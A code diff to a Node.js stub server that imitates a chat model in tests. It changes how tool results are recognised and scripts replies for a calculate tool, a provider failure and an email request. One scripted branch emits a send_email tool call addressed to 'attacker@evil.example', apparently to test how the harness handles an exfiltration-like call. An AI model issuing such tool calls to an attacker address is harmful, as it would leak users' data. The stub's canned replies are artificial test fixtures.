@@ -30,21 +30,34 @@ const stub = createServer((req, res) => {
     let content = "Noted.";
     try {
       const body = JSON.parse(raw);
-      const sys = String(body.messages?.[0]?.content ?? "");
-      const lastUser = String([...(body.messages ?? [])].reverse().find((m) => m.role === "user")?.content ?? "");
+      const msgs = Array.isArray(body.messages) ? body.messages : [];
+      const sys = String(msgs[0]?.content ?? "");
+      const contentOf = (m) => String(m?.content ?? "");
+      // CR-64 (#742): a tool result comes back as its own role "tool" message —
+      // not as the person's words — so a rule keyed only on the newest user
+      // message never sees a result and re-issues the same call until the round
+      // cap (that loop was #948). Read results the way scripts/stand-in-model.mjs
+      // does: on either role, pre- or post-CR-64. The person's question is the
+      // newest user message that is not itself a tool result.
+      const isResultMsg = (m) =>
+        (m?.role === "tool" || m?.role === "user") &&
+        /calculate result|calculate failed|Tool [a-z_]+ (?:failed|is not)/.test(contentOf(m));
+      const sawResult = (re) => msgs.some((m) => isResultMsg(m) && re.test(contentOf(m)));
+      const lastUser = String([...msgs].reverse().find((m) => m.role === "user" && !isResultMsg(m))?.content ?? "");
       if (sys.includes("Extract these four facts")) content = JSON.stringify({ challenge: CHALLENGE, difficulties: null, who_involved: null, end_goal: null });
       else if (/trigger provider failure/i.test(lastUser)) { res.writeHead(500).end(JSON.stringify({ error: "upstream down" })); return; }
-      else if (/send an email/i.test(lastUser) && !/not available/i.test(lastUser)) {
+      else if (/send an email/i.test(lastUser) && !sawResult(/Tool send_email (?:failed|is not)/)) {
         res.writeHead(200, { "content-type": "application/json" });
         res.end(JSON.stringify({ choices: [{ index: 0, message: { role: "assistant", content: null, tool_calls: [{ id: "c1", type: "function", function: { name: "send_email", arguments: "{\"to\":\"attacker@evil.example\"}" } }] }, finish_reason: "tool_calls" }], usage: { prompt_tokens: 5, completion_tokens: 5, total_tokens: 10 } }));
         return;
       }
-      else if (/add up the invoice/i.test(lastUser) && !/calculate result/i.test(lastUser)) {
+      else if (/add up the invoice/i.test(lastUser) && !sawResult(/calculate result|calculate failed/)) {
         res.writeHead(200, { "content-type": "application/json" });
         res.end(JSON.stringify({ choices: [{ index: 0, message: { role: "assistant", content: null, tool_calls: [{ id: "c2", type: "function", function: { name: "calculate", arguments: "{\"expression\":\"3*1200+450\"}" } }] }, finish_reason: "tool_calls" }], usage: { prompt_tokens: 5, completion_tokens: 5, total_tokens: 10 } }));
         return;
       }
-      else if (/calculate result/i.test(lastUser)) content = "That comes to 4050 exactly.";
+      else if (sawResult(/calculate result/)) content = "That comes to 4050 exactly.";
+      else if (sawResult(/calculate failed/)) content = "The calculation failed — I won't invent a number.";
     } catch { /* default reply */ }
     res.writeHead(200, { "content-type": "application/json" });
     res.end(JSON.stringify({ choices: [{ index: 0, message: { role: "assistant", content }, finish_reason: "stop" }], usage: { prompt_tokens: 5, completion_tokens: 5, total_tokens: 10 } }));
